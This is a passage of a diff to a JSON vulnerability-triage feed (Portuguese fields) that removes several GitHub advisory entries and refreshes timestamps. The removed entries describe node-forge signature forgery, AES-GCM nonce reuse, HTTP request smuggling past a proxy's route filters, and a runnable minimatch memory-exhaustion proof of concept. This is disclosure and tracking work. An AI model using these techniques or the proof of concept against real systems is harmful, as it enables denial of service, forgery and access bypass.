(node:internal/process/task_queues:90:21) {\n  errno: -54,\n  code: 'ECONNRESET',\n  syscall: 'read'\n}\n\nNode.js v24.22.3\n```\n\n### Impact\n\nA remote unauthenticated attacker can crash the whole gateway process with a single `Upgrade` request and a TCP RST, even when `on.error` and the server's `error` and `clientError` events are all handled.",
-      "source": "GitHub Security Advisories",
-      "source_url": "https://github.com/advisories/GHSA-hvp5-3mrg-q5hg",
-      "published": "2026-12-01T18:41:09+00:00",
-      "cvss": 7.5,
-      "severity": "high",
-      "products": "Não informado na fonte",
-      "versions": "Consultar versões e CPE na fonte original",
-      "exploited": "Não confirmado",
-      "remediation": "Não informado na fonte",
-      "verification": "Registro publicado pela fonte consultada",
-      "stack_match": [],
-      "priority": "P4",
-      "recommended_action": "Manter em acompanhamento e verificar se o produto existe no ambiente.",
-      "hunting": "Pesquisar CVE-2026-140102 nos logs de firewall, EDR, servidores e telemetria disponível.",
-      "ghsa": "GHSA-hvp5-3mrg-q5hg",
-      "sources": [
-        "GitHub Security Advisories"
-      ],
-      "first_seen": "2026-12-02T16:51:19.020307+00:00",
-      "last_seen": "2026-12-02T17:24:36.599044+00:00",
-      "status": "Novo"
-    },
-    {
-      "id": "CVE-2026-85393",
-      "cve": "CVE-2026-85393",
-      "title": "node-forge: RSA PKCS#1 v1.5 signature forgery via extra elements in nested DigestAlgorithm",
-      "description": "### Summary\nRSASSA-PKCS1-v1_5 signature verification (`publicKey.verify()` with the default scheme, also used by X.509 certificate and PKCS#7 verification) ignored extra elements inside the nested DigestAlgorithm SEQUENCE of the DigestInfo. For RSA keys with a low public exponent (e=3) this allows signatures to be forged for an arbitrary message without the private key. This is an incomplete fix of CVE-2026-33894. Fixed in node-forge 1.4.1.\n\n### Details\nIn `lib/rsa.js`, `key.verify()` with the default `RSASSA-PKCS1-V1_5` scheme removes the padding, parses the recovered DigestInfo with `asn1.fromDer()` and checks it with `asn1.validate()` against `digestInfoValidator`. The fix for CVE-2026-33894 (GHSA-ppp5-5v6c-4jwp) added a check on the element count of the outer DigestInfo SEQUENCE only. `asn1.validate()` ignores extra children of the nested DigestAlgorithm SEQUENCE, so elements placed after the OID and NULL parameters were neither validated nor counted. They give an attacker a block of freely chosen bytes inside an accepted DigestInfo, enough to construct a signature that verifies for an arbitrary message without the private key when the public exponent is small (Bleichenbacher-style forgery).\n\nRFC 8017 section 8.2.2 verifies a signature by encoding the expected EMSA-PKCS1-v1_5 message and comparing it with the recovered one; section 9.2 defines the DigestInfo encoding.\n\nThe fix adds `_encodeDigestInfo()`, which DER-encodes the expected DigestInfo from the digest algorithm OID and the digest (with and without NULL parameters). Verification now requires the recovered DigestInfo to match one of these encodings byte for byte. This also fixes the related non-canonical encoding issue GHSA-6qrw-m8cv-hcxf.\n\n#### Patches\nFixed in node-forge 1.4.1. Verification now re-encodes the expected DigestInfo and requires a byte-for-byte match (RFC 8017 section 8.2.2).\n\n#### Workarounds\nDo not use RSA keys with a low public exponent (e=3) for signature verification.\n\n#### Resources\n- https://github.com/digitalbazaar/forge/issues/1149\n- https://www.rfc-editor.org/rfc/rfc8017#section-8.2.2\n- https://www.rfc-editor.org/rfc/rfc8017#section-9.2\n- CVE-2026-33894 / https://github.com/digitalbazaar/forge/security/advisories/GHSA-ppp5-5v6c-4jwp (incomplete fix)\n- https://github.com/advisories/GHSA-86w9-cpqp-85rv (global advisory for CVE-2026-85393)\n- https://github.com/advisories/GHSA-6qrw-m8cv-hcxf (related, same fix)\n- Fix based on https://github.com/digitalbazaar/forge/pull/1159",
-      "source": "GitHub Security Advisories",
-      "source_url": "https://github.com/advisories/GHSA-2g46-22mc-6gwp",
-      "published": "2026-12-01T17:53:12+00:00",
-      "cvss": 7.5,
-      "severity": "high",
-      "products": "Não informado na fonte",
-      "versions": "Consultar versões e CPE na fonte original",
-      "exploited": "Não confirmado",
-      "remediation": "Não informado na fonte",
-      "verification": "Registro publicado pela fonte consultada",
-      "stack_match": [],
-      "priority": "P4",
-      "recommended_action": "Manter em acompanhamento e verificar se o produto existe no ambiente.",
-      "hunting": "Pesquisar CVE-2026-85393 nos logs de firewall, EDR, servidores e telemetria disponível.",
-      "ghsa": "GHSA-2g46-22mc-6gwp",
-      "sources": [
-        "GitHub Security Advisories"
-      ],
-      "first_seen": "2026-12-02T16:51:19.020307+00:00",
-      "last_seen": "2026-12-02T17:24:36.599044+00:00",
+      "last_seen": "2026-12-02T19:33:41.206599+00:00",
       "status": "Novo"
     },
     {
@@ -471,7 +147,7 @@
         "GitHub Security Advisories"
       ],
       "first_seen": "2026-12-02T16:51:19.020307+00:00",
-      "last_seen": "2026-12-02T17:24:36.599044+00:00",
+      "last_seen": "2026-12-02T19:33:41.206599+00:00",
       "status": "Novo"
     },
     {
@@ -498,34 +174,7 @@
         "GitHub Security Advisories"
       ],
       "first_seen": "2026-12-02T16:51:19.020307+00:00",
-      "last_seen": "2026-12-02T17:24:36.599044+00:00",
-      "status": "Novo"
-    },
-    {
-      "id": "CVE-2026-140014",
-      "cve": "CVE-2026-140014",
-      "title": "cookie: Private cookie nonces can repeat in processes that fork",
-      "description": "## Who is affected\n\nOnly applications that call `fork()` and then add private (encrypted) cookies on the thread that forked, in more than one of the resulting processes. This is an uncommon way to deploy a Rust web application. In particular:\n\n * **Rocket is not affected.**\n * **axum is not affected as normally run.** It is affected only when an application forks worker processes itself and runs each on a current-thread runtime. See \"Rocket and axum\" below.\n * Applications that never fork are not affected. This includes all applications on Windows.\n * Signed cookies (`SignedJar`) are not affected.\n\nThe exact conditions are listed under \"Conditions\" below.\n\n## Description\n\nPrivate cookies are sealed with AES-256-GCM using a random 96-bit nonce. Affected versions drew the nonce from `rand`'s thread-local generator, `rand::thread_rng()`. That generator hands out bytes from an internal buffer and only notices that the process has forked when the buffer is refilled. A process that forks therefore continues, in both the parent and the child, from the same buffered bytes, and the private cookies sealed first on each side of the fork use the same nonces.\n\n## Impact\n\nReusing a nonce under the same key breaks AES-GCM. From two private cookies that share a nonce, an attacker can:\n\n * recover the XOR of the two plaintexts, and thus either plaintext if the other is known, and\n * recover the GHASH authentication key and forge private cookies, with a name and value of their choosing, that the application accepts as authentic.\n\nThe nonce is the first 12 bytes of a private cookie's (base64-decoded) value, so a repeated nonce is visible to anyone who holds two such cookies.\n\nExploitation requires the uncommon deployment described above, and only the first private cookies added after a fork are affected: at most 21 per process. An attacker must obtain two of them, from two different processes.\n\n## Conditions\n\nAll of the following must hold:\n\n 1. The target is a Unix-like system and the process calls `fork()` without a subsequent `exec()`.\n 2. The thread that calls `fork()` used `rand::thread_rng()` at any point before the fork. Any use counts, including `Key::generate()`, adding a private cookie, or a call made by an unrelated crate.\n 3. After the fork, private cookies are added on that same thread in two or more of the resulting processes: the parent and a child, or several children.\n 4. Those processes use the same `Key`.\n\nWhen they hold, at most the first 21 private cooki",
-      "source": "GitHub Security Advisories",
-      "source_url": "https://github.com/advisories/GHSA-8wcq-xq25-7fhm",
-      "published": "2026-12-01T19:00:12+00:00",
-      "cvss": 6.5,
-      "severity": "medium",
-      "products": "Não informado na fonte",
-      "versions": "Consultar versões e CPE na fonte original",
-      "exploited": "Não confirmado",
-      "remediation": "Não informado na fonte",
-      "verification": "Registro publicado pela fonte consultada",
-      "stack_match": [],
-      "priority": "P4",
-      "recommended_action": "Manter em acompanhamento e verificar se o produto existe no ambiente.",
-      "hunting": "Pesquisar CVE-2026-140014 nos logs de firewall, EDR, servidores e telemetria disponível.",
-      "ghsa": "GHSA-8wcq-xq25-7fhm",
-      "sources": [
-        "GitHub Security Advisories"
-      ],
-      "first_seen": "2026-12-02T16:51:19.020307+00:00",
-      "last_seen": "2026-12-02T17:24:36.599044+00:00",
+      "last_seen": "2026-12-02T19:33:41.206599+00:00",
       "status": "Novo"
     },
     {
@@ -552,7 +201,7 @@
         "GitHub Security Advisories"
       ],
       "first_seen": "2026-12-02T16:51:19.020307+00:00",
-      "last_seen": "2026-12-02T17:24:36.599044+00:00",
+      "last_seen": "2026-12-02T19:33:41.206599+00:00",
       "status": "Novo"
     },
     {
@@ -579,7 +228,7 @@
         "GitHub Security Advisories"
       ],
       "first_seen": "2026-12-02T16:51:19.020307+00:00",
-      "last_seen": "2026-12-02T17:24:36.599044+00:00",
+      "last_seen": "2026-12-02T19:33:41.206599+00:00",
       "status": "Novo"
     },
     {
@@ -606,7 +255,7 @@
         "GitHub Security Advisories"
       ],
       "first_seen": "2026-12-02T16:51:19.020307+00:00",
-      "last_seen": "2026-12-02T17:24:36.599044+00:00",
+      "last_seen": "2026-12-02T19:33:41.206599+00:00",
       "status": "Novo"
     },
     {
@@ -633,34 +282,7 @@
         "GitHub Security Advisories"
       ],
       "first_seen": "2026-12-02T16:51:19.020307+00:00",
-      "last_seen": "2026-12-02T17:24:36.599044+00:00",
-      "status": "Novo"
-    },
-    {
-      "id": "CVE-2026-140007",
-      "cve": "CVE-2026-140007",
-      "title": "minimatch: Global pattern cache retains large expansions, enabling memory exhaustion",
-      "description": "## Summary\n\nminimatch 11.0.3 through 11.0.7 retain the 256 most recent compiled `Minimatch` objects in a module-level cache. The cache is bounded only by entry count; each object can retain up to 100,000 expanded pattern rows. An application that passes untrusted, unique patterns to the top-level `minimatch()` function can therefore be terminated with a few very small inputs.\n\n## Root cause\n\nCommit `52d2aecceb71dae7f1b19675e74e044eb472c1e6` changed `minimatch()` to store each compiled object in a 256-entry `Map`. The key includes the complete pattern and options, so unique attacker-controlled patterns create distinct retained entries. There is no total cache-weight or per-entry expansion limit below the existing `braceExpandMax` default of 100,000.\n\nThe cache first ships in 11.0.3. Version 11.0.1 is a confirmed negative control.\n\n## Proof of concept\n\nInstall minimatch 11.0.4, save as `poc.mjs`, and run with `node --max-old-space-size=128 --expose-gc poc.mjs`:\n\n```js\nimport { minimatch } from 'minimatch'\n\nfor (let i = 0; i < 4; i++) {\n  const pattern = `{1..100000}/unique-${i}`\n  minimatch('no-match', pattern, { optimizationLevel: 2 })\n  global.gc()\n  console.log(i + 1, process.memoryUsage())\n}\n```\n\nOn 11.0.4, the process terminates with:\n\n```text\nFATAL ERROR: Ineffective mark-compacts near heap limit\nAllocation failed - JavaScript heap out of memory\n```\n\nThe same command exits normally on 11.0.1. With three calls and the normal heap limit, forced-GC heap grew from 4.36 MB to 112.27 MB and RSS from 50.9 MB to 262.7 MB.\n\nAs a smaller repeated control, ten independent processes each compiled ten unique 5,000-expansion patterns. On 11.0.4 the cached top-level function retained a median 17,371,504 heap bytes after forced GC. The direct `new Minimatch()` control retained 234,000 bytes, and the 11.0.1 top-level function showed no measurable retained-heap growth.\n\n## Impact\n\nApplications that accept attacker-controlled glob patterns and call the top-level `minimatch()` function can be crashed through memory exhaustion. Applications using only trusted patterns are not exposed. No confidentiality, integrity, filesystem, or code-execution impact is claimed.\n\nConfirmed affected: 11.0.3 through 11.0.7. No patched version is currently available.\n\n## Suggested remediation\n\nBound the cache by total retained weight or expansion count and do not cache large compiled patterns. Removing the global cache or making it opt-in for trusted patterns would also prevent the retention",
-      "source": "GitHub Security Advisories",
-      "source_url": "https://github.com/advisories/GHSA-hqmv-qgp3-jx75",
-      "published": "2026-12-01T18:05:29+00:00",
-      "cvss": 5.9,
-      "severity": "medium",
-      "products": "Não informado na fonte",
-      "versions": "Consultar versões e CPE na fonte original",
-      "exploited": "Não confirmado",
-      "remediation": "Não informado na fonte",
-      "verification": "Registro publicado pela fonte consultada",
-      "stack_match": [],
-      "priority": "P4",
-      "recommended_action": "Manter em acompanhamento e verificar se o produto existe no ambiente.",
-      "hunting": "Pesquisar CVE-2026-140007 nos logs de firewall, EDR, servidores e telemetria disponível.",
-      "ghsa": "GHSA-hqmv-qgp3-jx75",
-      "sources": [
-        "GitHub Security Advisories"
-      ],
-      "first_seen": "2026-12-02T16:51:19.020307+00:00",
-      "last_seen": "2026-12-02T17:24:36.599044+00:00",
+      "last_seen": "2026-12-02T19:33:41.206599+00:00",
       "status": "Novo"
     },
     {
@@ -687,7 +309,7 @@
         "GitHub Security Advisories"
       ],
       "first_seen": "2026-12-02T16:51:19.020307+00:00",
-      "last_seen": "2026-12-02T17:24:36.599044+00:00",
+      "last_seen": "2026-12-02T19:33:41.206599+00:00",
       "status": "Novo"
     },
     {
@@ -714,7 +336,7 @@
         "GitHub Security Advisories"
       ],
       "first_seen": "2026-12-02T16:51:19.020307+00:00",
-      "last_seen": "2026-12-02T17:24:36.599044+00:00",
+      "last_seen": "2026-12-02T19:33:41.206599+00:00",
       "status": "Novo"
     },
     {
@@ -741,7 +363,7 @@
         "GitHub Security Advisories"
       ],
       "first_seen": "2026-12-02T16:51:19.020307+00:00",
-      "last_seen": "2026-12-02T17:24:36.599044+00:00",
+      "last_seen": "2026-12-02T19:33:41.206599+00:00",
       "status": "Novo"
     },
     {
@@ -768,7 +390,7 @@
         "GitHub Security Advisories"
       ],
       "first_seen": "2026-12-02T16:51:19.020307+00:00",
-      "last_seen": "2026-12-02T17:24:36.599044+00:00",
+      "last_seen": "2026-12-02T19:33:41.206599+00:00",
       "status": "Novo"
     },
     {
@@ -795,88 +417,7 @@
         "GitHub Security Advisories"
       ],
       "first_seen": "2026-12-02T16:51:19.020307+00:00",
-      "last_seen": "2026-12-02T17:24:36.599044+00:00",
-      "status": "Novo"
-    },
-    {
-      "id": "CVE-2026-140006",
-      "cve": "CVE-2026-140006",
-      "title": "minimatch: minimatch.escape() output matches more or less than the literal input",
-      "description": "### Summary\n\n`minimatch.escape()` is documented to \"Escape all magic characters in a glob pattern, so that it will only ever match literal strings.\" (README, section `minimatch.escape(pattern, options = {})`). In minimatch 11.0.5 (latest release; `main` is at the `v11.0.5` tag, commit `ea0a4a6`) four classes of input break that contract:\n\n1. A leading `!` is left unescaped. `escape('!secret.txt')` returns `'!secret.txt'`, which is a negated pattern. It matches every path except `secret.txt`, for example `passwd`. This holds in POSIX mode and in `windowsPathsNoEscape` mode.\n2. A leading `#` is left unescaped. `escape('#notes.md')` returns `'#notes.md'`, which is a comment pattern. It matches nothing, including `#notes.md`. This holds in both modes.\n3. An escaped backslash does not survive brace expansion. For the user text `x\\*` (x, backslash, star), `escape()` returns `x\\\\\\*`. Alone, that pattern matches only the literal. When the pattern also contains a brace group, brace-expansion turns `\\\\` back into a single `\\`, so the `*` becomes a live wildcard. The brace group can come from the caller (`escape(u) + '.{js,ts}'`) or, with default options, from the user text itself (`escape('x\\\\*{,}')`).\n4. With `{ windowsPathsNoEscape: true, magicalBraces: true }`, `escape('x{a,b}')` returns `x[{]a,b[}]`. Brace-expansion does not know `[...]` classes and expands it to `x[]a]` and `x[b[]`. The pattern matches `xa` and does not match `x{a,b}`.\n\nThe README documents negation and comments for patterns in general (README lines 484-493). The `escape()` section does not mention them, and its contract (\"only ever match literal strings\") is what callers rely on. The README warns that building a matcher from untrusted user patterns is unsafe. `escape()` is the documented way to make text match only as a literal (README.md:213-214), which is how callers embed untrusted text. These cases are inside that boundary. Behaviors 1 and 3 widen a match (fail open for an allowlist). Behavior 2 empties a match (fail open for a denylist or ignore list). Behavior 4 does both.\n\n### Details\n\nAll line numbers refer to tag `v11.0.5`. brace-expansion line numbers refer to brace-expansion 5.0.12, the version installed under `^5.0.12` at test time, file `dist/commonjs/index.js`.\n\n**Behavior 1: leading `!`.**\n- `src/escape.ts:22-24`: the comment states that `!` needs no escaping because the parens that make extglobs magic are escaped. That is true for `!(...)`. It ignores pattern-level negation.\n- ",
-      "source": "GitHub Security Advisories",
-      "source_url": "https://github.com/advisories/GHSA-c859-jr93-m5j4",
-      "published": "2026-12-01T18:06:47+00:00",
-      "cvss": 5.4,
-      "severity": "medium",
-      "products": "Não informado na fonte",
-      "versions": "Consultar versões e CPE na fonte original",
-      "exploited": "Não confirmado",
-      "remediation": "Não informado na fonte",
-      "verification": "Registro publicado pela fonte consultada",
-      "stack_match": [],
-      "priority": "P4",
-      "recommended_action": "Manter em acompanhamento e verificar se o produto existe no ambiente.",
-      "hunting": "Pesquisar CVE-2026-140006 nos logs de firewall, EDR, servidores e telemetria disponível.",
-      "ghsa": "GHSA-c859-jr93-m5j4",
-      "sources": [
-        "GitHub Security Advisories"
-      ],
-      "first_seen": "2026-12-02T16:51:19.020307+00:00",
-      "last_seen": "2026-12-02T17:24:36.599044+00:00",
-      "status": "Novo"
-    },
-    {
-      "id": "CVE-2026-140103",
-      "cve": "CVE-2026-140103",
-      "title": "http-proxy-middleware smuggles a second request when fixRequestBody runs before body arrival",
-      "description": "### Summary\n\n`fixRequestBody` treats `req.readableLength === 0` as proof that a body parser consumed the request body. The same value is observed before any body byte has arrived. An unauthenticated client can therefore send the request headers first, wait one event-loop turn, and then send a body containing a complete second HTTP request.\n\nWhen a body-parser 1.x parser declined the declared media type, it has already assigned a truthy `req.body` but has not consumed the stream. `fixRequestBody` serializes that empty body, changes the upstream `Content-Length`, and writes it. `httpxy` subsequently pipes the still-live request stream into the same upstream request. The backend consumes the synthesized body at the declared length and parses the attacker's withheld bytes as a second request on the persistent connection.\n\nThat second request bypasses the gateway's route filter, explicit `/admin` denial, and trusted-header normalization. On the default 4.2.0 upstream pool, a following request can also receive the smuggled request's response. The PoC below uses no attacker credential: a public `/api/thing` request produces a backend `/admin/secret` request carrying the attacker-selected internal identity header, and an attacker-controlled follow-up receives `SECRET_ADMIN_ONLY`.\n\n### Details\n\nThe vulnerable guard is in [`src/handlers/fix-request-body.ts:30-39`](https://github.com/chimurai/http-proxy-middleware/blob/1c8255248e619ec01fd20e6eb1f660f7a1e38221/src/handlers/fix-request-body.ts#L30-L39):\n\n```ts\n// skip fixRequestBody() when req.readableLength not 0 (bodyParser failure)\nif (req.readableLength !== 0) {\n  return;\n}\n\nconst requestBody = req.body;\n\nif (!requestBody) {\n  return;\n}\n```\n\n`readableLength` reports bytes currently buffered in the readable queue. It is zero both after a parser drains the stream and before the client sends the body. The client controls which state applies by controlling body arrival.\n\nWith body-parser 1.20.3, [`json()` assigns `req.body = req.body || {}` before its media-type test](https://github.com/expressjs/body-parser/blob/1.20.3/lib/types/json.js#L101-L123). A request declared as `application/x-www-form-urlencoded` therefore reaches the proxy with a truthy empty object even when only `express.json()` is mounted. [Body-parser 2.2.0 initializes a previously absent body to `undefined`](https://github.com/expressjs/body-parser/blob/2.2.0/lib/types/json.js#L86-L95), so the second guard returns; the relevant prerequisite is the body-",
-      "source": "GitHub Security Advisories",
-      "source_url": "https://github.com/advisories/GHSA-vp89-2qrg-8fwc",
-      "published": "2026-12-01T18:15:48+00:00",
-      "cvss": 5.4,
-      "severity": "medium",
-      "products": "Não informado na fonte",
-      "versions": "Consultar versões e CPE na fonte original",
-      "exploited": "Não confirmado",
-      "remediation": "Não informado na fonte",
-      "verification": "Registro publicado pela fonte consultada",
-      "stack_match": [],
-      "priority": "P4",
-      "recommended_action": "Manter em acompanhamento e verificar se o produto existe no ambiente.",
-      "hunting": "Pesquisar CVE-2026-140103 nos logs de firewall, EDR, servidores e telemetria disponível.",
-      "ghsa": "GHSA-vp89-2qrg-8fwc",
-      "sources": [
-        "GitHub Security Advisories"
-      ],
-      "first_seen": "2026-12-02T16:51:19.020307+00:00",
-      "last_seen": "2026-12-02T17:24:36.599044+00:00",
-      "status": "Novo"
-    },
-    {
-      "id": "CVE-2026-140012",
-      "cve": "CVE-2026-140012",
-      "title": "Terser: Input sourcemap sourcesContent leaks, revealing input source code",
-      "description": "### Impact\n\nLeakage of user source code, which may include comments, constants with secret tokens, etc.\n\nWhen using Terser with an input sourcemap (sourceMap.content), and this input sourcemap has original source information (`sourcesContent`), Terser leaks this `sourcesContent` into the output, even when the user specified `includeSources: false` to opt-out.\n\n### Details\n\nTo help developers debug their JS applications, Terser's minify function reads and produces [source maps](https://developer.mozilla.org/en-US/docs/Glossary/Source_map).\n\nTo minify a JS file that has a corresponding source map, and generate a source map in turn, we call Terser's minify function like so:\n\n```js\nconst out = await minify(INPUTFILE, {\n    sourceMap: {\n        content: INPUTMAP,\n    },\n});\nout.map // output source map\n```\n\nSource maps may contain the content of files, in their `sourcesContent` property. Files which may include secrets.\n \nTerser shouldn't include `sourcesContent` by default, unless we pass `includeSources: true` under `sourceMap` options.\n\nBut it does include the `sourcesContent` of  the INPUTMAP even if `includeSources: false`, which is the leak we're discussing.\n\n### Patches\n\nThe problem will be patched in version `5.51.3`, and `4.8.2`.\n\n### Workarounds\n\nDo not use an input sourcemap (`sourceMap.content` option).",
-      "source": "GitHub Security Advisories",
-      "source_url": "https://github.com/advisories/GHSA-6jpm-p5cq-9q44",
-      "published": "2026-12-01T18:35:11+00:00",
-      "cvss": 5.3,
-      "severity": "medium",
-      "products": "Não informado na fonte",
-      "versions": "Consultar versões e CPE na fonte original",
-      "exploited": "Não confirmado",
-      "remediation": "Não informado na fonte",
-      "verification": "Registro publicado pela fonte consultada",
-      "stack_match": [],
-      "priority": "P4",
-      "recommended_action": "Manter em acompanhamento e verificar se o produto existe no ambiente.",
-      "hunting": "Pesquisar CVE-2026-140012 nos logs de firewall, EDR, servidores e telemetria disponível.",
-      "ghsa": "GHSA-6jpm-p5cq-9q44",
-      "sources": [
-        "GitHub Security Advisories"
-      ],
-      "first_seen": "2026-12-02T16:51:19.020307+00:00",
-      "last_seen": "2026-12-02T17:24:36.599044+00:00",
+      "last_seen": "2026-12-02T19:33:41.206599+00:00",
       "status": "Novo"
     },
     {
@@ -903,7 +444,7 @@
         "GitHub Security Advisories"
       ],
       "first_seen": "2026-12-02T16:51:19.020307+00:00",
-      "last_seen": "2026-12-02T17:24:36.599044+00:00",
+      "last_seen": "2026-12-02T19:33:41.206599+00:00",
       "status": "Novo"
     },
     {
@@ -930,7 +471,7 @@
         "GitHub Security Advisories"
       ],
       "first_seen": "2026-12-02T16:51:19.020307+00:00",
-      "last_seen": "2026-12-02T17:24:36.599044+00:00",
+      "last_seen": "2026-12-02T19:33:41.206599+00:00",
       "status": "Novo"
     },
     {
@@ -957,34 +498,7 @@
         "GitHub Security Advisories"
       ],
       "first_seen": "2026-12-02T16:51:19.020307+00:00",
-      "last_seen": "2026-12-02T17:24:36.599044+00:00",
-      "status": "Novo"
-    },
-    {
-      "id": "github-security-advisories-siyuan-publish-service-exposes-block-memos-to-readers",
-      "cve": "",
-      "title": "SiYuan Publish service exposes block memos to Readers",
-      "description": "### Impact\n\nThe SiYuan Publish service could include editor-authored block memos in rendered block responses sent to Readers. Visitors could also receive those memos when Publish authentication was disabled. This exposed private memo text associated with blocks the visitor could already read.\n\n### Affected versions and fix\n\nStable releases through 3.8.11 are affected. The 3.8.12 previews through alpha.3 and builds from the v3.9.0-alpha.1 source tag also predate the fix.\n\nThe fix targets SiYuan 3.8.12. Publish rendering omits block memos and inline memo text from Reader responses while preserving the visible document content. Administrator editing continues to show the original memos.\n\n[Security fix commit](https://github.com/siyuan-note/siyuan/commit/b54e69e74e6395e5382e65ff6545beec091fe541)",
-      "source": "GitHub Security Advisories",
-      "source_url": "https://github.com/advisories/GHSA-955h-xwp6-26x3",
-      "published": "2026-12-01T18:39:28+00:00",
-      "cvss": 4.3,
-      "severity": "medium",
-      "products": "Não informado na fonte",
-      "versions": "Consultar versões e CPE na fonte original",
-      "exploited": "Não confirmado",
-      "remediation": "Não informado na fonte",
-      "verification": "Registro publicado pela fonte consultada",
-      "stack_match": [],
-      "priority": "P4",
-      "recommended_action": "Manter em acompanhamento e verificar se o produto existe no ambiente.",
-      "hunting": "Pesquisar github-security-advisories-siyuan-publish-service-exposes-block-memos-to-readers nos logs de firewall, EDR, servidores e telemetria disponível.",
-      "ghsa": "GHSA-955h-xwp6-26x3",
-      "sources": [
-        "GitHub Security Advisories"
-      ],
-      "first_seen": "2026-12-02T16:51:19.020307+00:00",
-      "last_seen": "2026-12-02T17:24:36.599044+00:00",
+      "last_seen": "2026-12-02T19:33:41.206599+00:00",
       "status": "Novo"
     },
     {
@@ -1011,34 +525,7 @@
         "GitHub Security Advisories"
       ],
       "first_seen": "2026-12-02T16:51:19.020307+00:00",
-      "last_seen": "2026-12-02T17:24:36.599044+00:00",
-      "status": "Novo"
-    },
-    {
-      "id": "CVE-2026-140099",
-      "cve": "CVE-2026-140099",
-      "title": "Forge: RSA multi-prime private keys are read as two-prime keys, and signatures leak a factor of the modulus",
-      "description": "### Summary\n\n`pki.privateKeyFromPem()` and `pki.privateKeyFromAsn1()` ignore the RSAPrivateKey version and the otherPrimeInfos field, so a multi-prime RSA key is read with only its first two primes. Signatures made with such a key are invalid, and each one reveals a factor of the modulus to anyone who sees it. Fixed in node-forge 1.4.4.\n\n### Details\n\nRFC 8017 (A.1.2) allows RSA private keys with more than two primes: version 1, with the extra primes in `otherPrimeInfos`. node-forge only supports two-prime keys, but `pki.privateKeyFromAsn1()` in `lib/rsa.js` (used by `pki.privateKeyFromPem()`, PKCS#8 and PKCS#12 key parsing) never checked the version, and ASN.1 validation ignores the extra field. A multi-prime key is therefore read as if it were a two-prime key with modulus n, primes p and q, and the CRT values for p and q.\n\nforge's private-key operation uses the CRT with p and q, so its result is correct modulo p*q but not modulo the remaining primes. For a signature s made this way, s^e equals the encoded message modulo p*q but not modulo n, so gcd(s^e - EM, n) = p*q, where EM is the PKCS#1 encoding of the signed message, which a verifier can compute. One signature therefore splits n into p*q and the product of the other primes. For a three-prime key (the usual case; OpenSSL with `rsa_keygen_primes:3`) this reveals the third prime and leaves a two-prime modulus of about two thirds of the size: for a 2048-bit key, a 1366-bit RSA modulus instead of 2048 bits.\n\nDecryption with such a key fails, and the signatures don't verify, so applications that use a multi-prime key with forge see errors immediately. Keys generated by forge, by OpenSSL by default, by Node.js and by most other tools are two-prime and not affected.\n\nThe fix rejects RSAPrivateKeys with a version other than 0 or with otherPrimeInfos (\"Only two-prime RSAPrivateKey version 0 is supported.\"). This also rejects two-prime keys with an invalid version, as reported in https://github.com/digitalbazaar/forge/issues/1143.\n\n### Patches\nFixed in node-forge 1.4.4.\n\n### Workarounds\nDon't use multi-prime RSA keys with node-forge. Before loading a key from an untrusted or unknown source, check that its RSAPrivateKey version is 0. Multi-prime keys that were used to sign with node-forge should be replaced, since their signatures reveal a factor of the modulus.\n\n### Related\n- RFC 8017, appendix A.1.2 (RSA private key syntax): https://www.rfc-editor.org/rfc/rfc8017#appendix-A.1.2\n- Issue #1143 (RSAPrivateKey ver",
-      "source": "GitHub Security Advisories",
-      "source_url": "https://github.com/advisories/GHSA-w73w-hhm4-q25p",
-      "published": "2026-12-01T18:42:05+00:00",
-      "cvss": 3.7,
-      "severity": "low",
-      "products": "Não informado na fonte",
-      "versions": "Consultar versões e CPE na fonte original",
-      "exploited": "Não confirmado",
-      "remediation": "Não informado na fonte",
-      "verification": "Registro publicado pela fonte consultada",
-      "stack_match": [],
-      "priority": "P4",
-      "recommended_action": "Manter em acompanhamento e verificar se o produto existe no ambiente.",
-      "hunting": "Pesquisar CVE-2026-140099 nos logs de firewall, EDR, servidores e telemetria disponível.",
-      "ghsa": "GHSA-w73w-hhm4-q25p",
-      "sources": [
-        "GitHub Security Advisories"
-      ],
-      "first_seen": "2026-12-02T16:51:19.020307+00:00",
-      "last_seen": "2026-12-02T17:24:36.599044+00:00",
+      "last_seen": "2026-12-02T19:33:41.206599+00:00",
       "status": "Novo"
     },
     {
@@ -1065,7 +552,7 @@
         "GitHub Security Advisories"
       ],
       "first_seen": "2026-12-02T16:51:19.020307+00:00",
-      "last_seen": "2026-12-02T17:24:36.599044+00:00",
+      "last_seen": "2026-12-02T19:33:41.206599+00:00",
       "status": "Novo"
     },
     {
@@ -1092,7 +579,7 @@
         "GitHub Security Advisories"
       ],
       "first_seen": "2026-12-02T16:51:19.020307+00:00",
-      "last_seen": "2026-12-02T17:24:36.599044+00:00",
+      "last_seen": "2026-12-02T19:33:41.206599+00:00",
       "status": "Novo"
     },
     {
@@ -1119,7 +606,7 @@
         "GitHub Security Advisories"
       ],
       "first_seen": "2026-12-02T16:51:19.020307+00:00",
-      "last_seen": "2026-12-02T17:24:36.599044+00:00",
+      "last_seen": "2026-12-02T19:33:41.206599+00:00",
       "status": "Novo"
     },
     {
@@ -1146,7 +633,7 @@
         "GitHub Security Advisories"
       ],
       "first_seen": "2026-12-02T16:51:19.020307+00:00",
-      "last_seen": "2026-12-02T17:24:36.599044+00:00",
+      "last_seen": "2026-12-02T19:33:41.206599+00:00",
       "status": "Novo"
     },
     {
@@ -1173,7 +660,7 @@
         "GitHub Security Advisories"
       ],
       "first_seen": "2026-12-02T16:51:19.020307+00:00",
-      "last_seen": "2026-12-02T17:24:36.599044+00:00",
+      "last_seen": "2026-12-02T19:33:41.206599+00:00",
       "status": "Novo"
     },
     {
@@ -1200,7 +687,7 @@
         "GitHub Security Advisories"
       ],
       "first_seen": "2026-12-02T16:51:19.020307+00:00",
-      "last_seen": "2026-12-02T17:24:36.599044+00:00",
+      "last_seen": "2026-12-02T19:33:41.206599+00:00",
       "status": "Novo"
     },
     {
@@ -1227,7 +714,7 @@
         "GitHub Security Advisories"
       ],
       "first_seen": "2026-12-02T16:51:19.020307+00:00",
-      "last_seen": "2026-12-02T17:24:36.599044+00:00",
+      "last_seen": "2026-12-02T19:33:41.206599+00:00",
       "status": "Novo"
     },
     {
@@ -1254,7 +741,7 @@
         "GitHub Security Advisories"
       ],
       "first_seen": "2026-12-02T16:51:19.020307+00:00",
-      "last_seen": "2026-12-02T17:24:36.599044+00:00",
+      "last_seen": "2026-12-02T19:33:41.206599+00:00",
       "status": "Novo"
     },
     {
@@ -1281,7 +768,7 @@
         "GitHub Security Advisories"
       ],
       "first_seen": "2026-12-02T16:51:19.020307+00:00",
-      "last_seen": "2026-12-02T17:24:36.599044+00:00",
+      "last_seen": "2026-12-02T19:33:41.206599+00:00",
       "status": "Novo"
     },
     {
@@ -1308,7 +795,7 @@
